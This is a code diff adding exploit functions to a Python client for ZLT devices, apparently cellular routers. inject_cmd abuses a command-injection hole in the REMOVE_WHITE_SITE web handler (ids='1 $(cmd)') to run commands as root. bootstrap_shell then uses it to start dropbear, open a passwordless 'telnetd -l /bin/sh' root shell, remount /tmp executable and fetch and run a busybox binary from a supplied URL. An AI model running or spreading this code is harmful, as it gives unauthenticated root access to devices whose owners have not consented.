@@ -190,6 +190,115 @@ def reboot(client: ZltClient) -> Dict:
     return client.post("REBOOT_DEVICE")
 
 
+INJECT_GOFORM = "REMOVE_WHITE_SITE"
+
+
+def inject_cmd(client: ZltClient, cmd: str) -> Dict:
+    """Run one shell command as root through goformId=REMOVE_WHITE_SITE.
+
+    The whitelist-delete handler pastes its ``ids`` field into a shell command,
+    so ``ids="1 $(cmd)"`` executes cmd as root. It needs a web login but no
+    prior shell, which makes it the only exec lever on a build that ships no
+    daemon of its own (see SPEC "box2 dropbear").
+    """
+    if not cmd or not cmd.strip():
+        raise ValueError("no command given")
+    return client.post(INJECT_GOFORM, ids="1 $(%s)" % cmd.strip())
+
+
+def bootstrap_shell(client: ZltClient, host: str, *, busybox_url: str = "",
+                    port: int = TELNET_PORT, ssh_port: int = SSH_PORT,
+                    source_ip: Optional[str] = None,
+                    wait: float = 15.0) -> Dict:
+    """Start a root daemon by injection only, then wait for its port.
+
+    Ladder, cheapest and least invasive first:
+
+    1. the unit's own daemons, for a build that ships one (the DEMO build has
+       /usr/sbin/dropbear with host keys, but no telnetd binary);
+    2. the unit's own busybox telnetd applet, where busybox has it;
+    3. a downloaded busybox, only when the caller serves one.
+
+    A download needs /tmp executable, and the injected command runs on a build
+    whose /tmp is noexec, so the remount happens right before that step rather
+    than up front.
+
+    `busybox_url` is where the caller serves its bundled busybox. Everything is
+    unhardcoded: unit, download source and ports all come from the caller.
+
+    Returns {"ok", "steps", "telnet_open", "ssh_open", "transport", "error"}.
+    """
+    out = {"ok": False, "steps": [], "telnet_open": False, "ssh_open": False,
+           "transport": None, "error": ""}
+
+    def done(port_open: bool, transport: str) -> Dict:
+        out.update(ok=port_open, transport=transport if port_open else None)
+        return out
+
+    def wait_any(t: float) -> bool:
+        end = time.time() + t
+        while time.time() < end:
+            if probe_port(host, port, timeout=1.5, source_ip=source_ip):
+                out["telnet_open"] = True
+                return True
+            if probe_port(host, ssh_port, timeout=1.5, source_ip=source_ip):
+                out["ssh_open"] = True
+                return True
+            time.sleep(0.5)
+        return False
+
+    # 0. A daemon may already be listening (another caller bootstrapped it, or
+    #    the unit's own boot hook started it), in which case pay for nothing.
+    if (probe_port(host, port, timeout=1.5, source_ip=source_ip)
+            or probe_port(host, ssh_port, timeout=1.5, source_ip=source_ip)):
+        if wait_any(1.0):
+            return done(True, "ssh" if out["ssh_open"] else "telnet")
+
+    # 1. The unit's own ssh daemon. dropbear daemonizes, so this is one short
+    #    command and no download, which is what the DEMO build can afford.
+    for db in ("/usr/sbin/dropbear", "/dropbear"):
+        keys = "-r /etc/dropbear/dropbear_rsa_host_key -r /etc/dropbear/dropbear_dss_host_key"
+        try:
+            inject_cmd(client, "[ -x %s ] && %s -p %d %s" % (db, db, ssh_port, keys))
+            out["steps"].append("native-dropbear")
+        except Exception:  # noqa: BLE001 - absent binary is not an error here
+            continue
+        if wait_any(max(4.0, wait / 2)):
+            return done(True, "ssh" if out["ssh_open"] else "telnet")
+
+    # 2. The unit's own busybox telnetd applet, where the build keeps it.
+    try:
+        inject_cmd(client, "busybox telnetd -l /bin/sh -p %d" % port)
+        out["steps"].append("own-busybox")
+    except Exception as e:  # noqa: BLE001
+        out["error"] = "injection failed: %s" % e
+        return out
+    if wait_any(max(4.0, wait / 2)):
+        return done(True, "ssh" if out["ssh_open"] else "telnet")
+
+    # 3. A busybox we serve. /tmp is noexec on the DEMO build, so unclamp it
+    #    first; the injected handler can bounce the link, so this is last.
+    if busybox_url:
+        dest = "/tmp/busybox"
+        fetch = ("busybox wget -q '%s' -O %s || wget -q '%s' -O %s"
+                 % (busybox_url, dest, busybox_url, dest))
+        try:
+            inject_cmd(client, "mount -o remount,exec,suid /tmp")
+            out["steps"].append("tmp-exec")
+            inject_cmd(client, fetch + " && chmod +x " + dest)
+            out["steps"].append("fetch-busybox")
+            inject_cmd(client, "%s telnetd -l /bin/sh -p %d" % (dest, port))
+            out["steps"].append("bundled-telnetd")
+        except Exception as e:  # noqa: BLE001
+            out["error"] = "injection failed: %s" % e
+            return out
+        if wait_any(wait):
+            return done(True, "ssh" if out["ssh_open"] else "telnet")
+
+    out["error"] = "no daemon came up (telnet %d / ssh %d)" % (port, ssh_port)
+    return out
+
+
 def inject_at(client: ZltClient, at_command: str) -> Dict:
     """The injection channel: goformId=send_at_tools, url=<AT command>.
 
